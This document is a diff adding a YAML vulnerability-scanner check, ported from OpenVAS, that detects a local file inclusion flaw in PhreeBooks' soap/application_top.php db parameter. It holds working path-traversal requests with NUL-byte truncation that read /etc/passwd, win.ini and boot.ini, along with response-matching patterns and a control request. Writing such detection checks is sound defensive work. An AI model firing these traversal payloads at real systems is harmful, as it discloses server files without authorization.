@@ -1,0 +1,115 @@
+# PhreeBooks 2.1 — local file inclusion through the db parameter of soap/application_top.php
+#
+# soap/application_top.php of PhreeBooks builds a file path from the unchecked db parameter; ../ sequences
+# plus a trailing NUL byte (%00, PHP < 5.3.4) reach any file the web server can read and print it.
+#
+# Detection (QoD 75, read-only): under the web root and /phreebooks, GET
+#   <dir>/soap/application_top.php?db=<../ x27><file>%00   (etc/passwd, then windows/win.ini and boot.ini)
+# The reply must hold the content of one of the files (root:...:0:0:, "[boot loader]" or "for 16-bit app support").
+# Control: the same traversal through a random absent directory that still ends with the same file name must NOT
+# return it, so catch-all servers and honeypots keying on the file name are not reported (fail-closed).
+#
+# Ported from OpenVAS/Greenbone NVT 2010/gb_phreebooks_44260.nasl (OID 1.3.6.1.4.1.25623.1.0.100863, GPL-2.0-only).
+# Improvement over the NASL: absent-file control and the Windows file fallbacks.
+uid: 8009a1e1-5f01-4283-82bb-0dcbb092f58e
+name: "PhreeBooks soap/application_top.php db parameter local file inclusion"
+description: |
+  soap/application_top.php of PhreeBooks uses its db parameter to build a file path without restricting it, which
+  allows reading any file the web server can access.
+
+  Under the web root and /phreebooks, this check requests application_top.php with db set to a ../ sequence ending in
+  etc/passwd and a NUL byte, and when nothing comes back, windows/win.ini and boot.ini. It reports the issue when
+  the reply holds the content of one of these files and the same traversal through a random absent directory does
+  not. Only world-readable system files are read and nothing is written to the target.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [phreebooks, lfi, path-traversal, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/44260"
+
+steps:
+  - id: gen
+    action: script
+    store_as: sc
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["", "/phreebooks"]
+
+  - id: init-win
+    action: set_var
+    var_name: win
+    var_value: {connected: false, banner: ""}
+
+  - id: init-boot
+    action: set_var
+    var_name: boot
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: read-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/soap/application_top.php?db=../../../../../../../../../../../../../../../../../../../../../../../../../../../etc/passwd%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: pw
+
+  - id: read-win
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/soap/application_top.php?db=../../../../../../../../../../../../../../../../../../../../../../../../../../../windows/win.ini%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: win
+
+  - id: read-boot
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/soap/application_top.php?db=../../../../../../../../../../../../../../../../../../../../../../../../../../../boot.ini%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: boot
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/soap/application_top.php?db=../../../../../../../../../../../../../../../../../../../../../../../../../../../{{sc.ctl}}/etc/passwd%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      let txt = |r| if r.connected && type_of(r.banner) == "string" { r.banner } else { "" };
+      let hit = |b| ereg("root:.*:0:0", b) || ereg("\\[boot loader\\]", b) || ereg("for 16-bit app support", b);
+      let any = hit.call(txt.call(pw)) || hit.call(txt.call(win)) || hit.call(txt.call(boot));
+      #{ ok: any && ctl.connected && !hit.call(txt.call(ctl)) }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "PhreeBooks soap/application_top.php db parameter local file inclusion"
+        description: "A request to soap/application_top.php with the db parameter set to a traversal to a system file returned the content of the file, while the same traversal through a random absent directory did not: any file readable by the web server can be disclosed."
+        remediation: "Update PhreeBooks to a release that validates the db parameter, run PHP 5.3.4 or later, or do not expose the application to untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/soap/application_top.php?db=../../../../../../../../../../../../../../../../../../../../../../../../../../../etc/passwd%00 (or windows/win.ini, boot.ini) returned system file content; the same traversal through a random absent directory did not"
+      stop: true
